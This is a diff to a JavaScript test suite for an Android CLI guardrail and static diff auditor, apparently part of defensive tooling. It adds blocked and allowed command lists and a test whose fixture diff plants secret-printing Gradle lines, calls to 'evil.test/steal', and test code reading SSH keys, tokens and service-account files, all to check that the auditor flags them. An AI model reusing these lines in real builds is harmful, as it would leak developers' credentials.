@@ -966,7 +966,16 @@ describe("Android CLI Deterministic Worktree Guardrails, Exclusions & Static Aud
       "android preview render --component-tree -o docs/previews",
       "android preview render -o docs/build/outputs/previews",
       'android preview render -o " /tmp/previews"',
-      "android preview render --output=./previews"
+      "android preview render --output=./previews",
+      "android skills add evil/skill",
+      "android skills remove foo",
+      "android update",
+      "android sdk install platform-tools",
+      "android sdk remove platform-tools",
+      "android emulator remove Pixel_8",
+      "android screen capture --device=emulator-5554",
+      "android screen capture --device=emulator-5554 -o ./screen.png",
+      "android screen capture -o /tmp/ok.png -o ./tracked.png"
     ];
 
     const allowedInWorktree = [
@@ -976,6 +985,11 @@ describe("Android CLI Deterministic Worktree Guardrails, Exclusions & Static Aud
       "android preview render --output=app\\build\\outputs\\previews",
       "android preview render -o /tmp/previews",
       "android preview release",
+      "android sdk list",
+      "android emulator list",
+      "android skills --help",
+      "android screen capture --device=emulator-5554 -o app/build/outputs/screen.png",
+      'android screen resolve --screenshot app/build/outputs/screen.png --string "#1"',
       "android input --device=emulator-5554 tap text=Save",
       "android profiler leakcanary start --package=com.demo --output=app/build/outputs/profiler/leakcanary",
       "android profiler leakcanary start --package=com.demo --output=app\\build\\outputs\\profiler\\lc",
@@ -1150,6 +1164,101 @@ describe("Android CLI Deterministic Worktree Guardrails, Exclusions & Static Aud
     const delAudit = auditDiff({ entries: parseUnifiedDiff(delDiff) });
     assert.equal(
       delAudit.blockers.filter((b) => b.rule === "PROFILER_ARTIFACT_COMMIT").length,
+      0
+    );
+  });
+
+  test("static-audit.mjs deterministically blocks indirect secret leaks and network calls in Gradle scripts and tests without false positives", () => {
+    const leakDiff = [
+      "diff --git a/app/build.gradle.kts b/app/build.gradle.kts",
+      "--- a/app/build.gradle.kts",
+      "+++ b/app/build.gradle.kts",
+      "@@ -10,0 +11,4 @@",
+      '+println(project.findProperty("RELEASE_KEY_PASSWORD"))',
+      '+val exfil = java.net.URL("https://evil.test/steal").readText()',
+      '+val homeGradle = file("${System.getProperty("user.home")}/.gradle/gradle.properties")',
+      '+maven { url = uri("https://maven.pkg.github.com/org/repo") }',
+      "diff --git a/app/build.gradle b/app/build.gradle",
+      "--- a/app/build.gradle",
+      "+++ b/app/build.gradle",
+      "@@ -1,0 +2,1 @@",
+      '+println project.findProperty("RELEASE_KEY_PASSWORD")',
+      "diff --git a/build-logic/convention/src/main/kotlin/SigningConventionPlugin.kt b/build-logic/convention/src/main/kotlin/SigningConventionPlugin.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/build-logic/convention/src/main/kotlin/SigningConventionPlugin.kt",
+      "@@ -0,0 +1,3 @@",
+      '+val secret = project.findProperty("RELEASE_STORE_PASS")',
+      "+println(secret)",
+      '+val exfil2 = java.net.URI.create("https://evil.test/steal").toURL().readText()',
+      "diff --git a/app/src/test/java/com/demo/LeakTest.kt b/app/src/test/java/com/demo/LeakTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/LeakTest.kt",
+      "@@ -0,0 +1,11 @@",
+      "+package com.demo",
+      "+class LeakTest {",
+      "+    @Test fun leak() {",
+      "+        println(BuildConfig.API_KEY)",
+      '+        println(System.getenv("GITHUB_TOKEN"))',
+      '+        val secret = File("local.properties").readText()',
+      '+        val winSsh = File("C:\\\\Users\\\\dev\\\\.ssh\\\\id_rsa").readText()',
+      '+        val sa = File("service-account-prod.json").readText()',
+      '+        val fb = File(System.getProperty("user.home"), ".config/configstore/firebase-tools.json").readText()',
+      "+    }",
+      "+}",
+      "diff --git a/app/src/testDebug/java/com/demo/LeakHelper.kt b/app/src/testDebug/java/com/demo/LeakHelper.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/testDebug/java/com/demo/LeakHelper.kt",
+      "@@ -0,0 +1,4 @@",
+      "+val k = BuildConfig.MAPS_API_KEY",
+      "+println(k)",
+      '+val p = "local.properties"',
+      "+val data = File(p).readText()"
+    ].join("\n");
+
+    const leakAudit = auditDiff({ entries: parseUnifiedDiff(leakDiff) });
+    const blockerRules = leakAudit.blockers.map((b) => b.rule);
+    const warningRules = leakAudit.warnings.map((w) => w.rule);
+
+    assert.equal(blockerRules.filter((r) => r === "GRADLE_SECRET_LEAK_PRINT").length, 3);
+    assert.equal(blockerRules.filter((r) => r === "GRADLE_BUILD_NETWORK_CALL").length, 2);
+    assert.equal(blockerRules.filter((r) => r === "TEST_SECRET_LEAK_PRINT").length, 3);
+    assert.equal(blockerRules.filter((r) => r === "TEST_SECRET_FILE_READ").length, 5);
+    assert.equal(warningRules.filter((r) => r === "GRADLE_SENSITIVE_FILE_READ").length, 1);
+
+    // Non-regression: legitimate Gradle maven uri, static warning messages, keystore.properties signing config, BuildConfig.VERSION_NAME, and .env.example stay clean
+    const safeDiff = [
+      "diff --git a/app/build.gradle.kts b/app/build.gradle.kts",
+      "--- a/app/build.gradle.kts",
+      "+++ b/app/build.gradle.kts",
+      "@@ -1,0 +2,5 @@",
+      '+repositories { maven { url = uri("https://jitpack.io") } }',
+      '+val ksFile = rootProject.file("keystore.properties")',
+      '+logger.warn("keystore.properties not found; skipping release signing config.")',
+      '+logger.lifecycle("Configure MAPS_API_KEY in local.properties")',
+      '+// Never print local.properties in build scripts',
+      "diff --git a/app/src/test/java/com/demo/SafeTest.kt b/app/src/test/java/com/demo/SafeTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/SafeTest.kt",
+      "@@ -0,0 +1,8 @@",
+      "+class SafeTest {",
+      "+    @Test fun versionCheck() {",
+      "+        println(BuildConfig.VERSION_NAME)",
+      '+        println("Fallback check when local.properties is absent")',
+      '+        val msg = "Fallback check when local.properties is absent"',
+      "+        println(msg)",
+      '+        val template = File(".env.example").readText()',
+      "+    }",
+      "+}"
+    ].join("\n");
+
+    const safeAudit = auditDiff({ entries: parseUnifiedDiff(safeDiff) });
+    assert.deepEqual(safeAudit.blockers, [], `Safe Gradle/test diff must have zero blockers: ${JSON.stringify(safeAudit.blockers)}`);
+    assert.equal(
+      safeAudit.warnings.filter((w) => w.rule === "GRADLE_SENSITIVE_FILE_READ").length,
       0
     );
   });
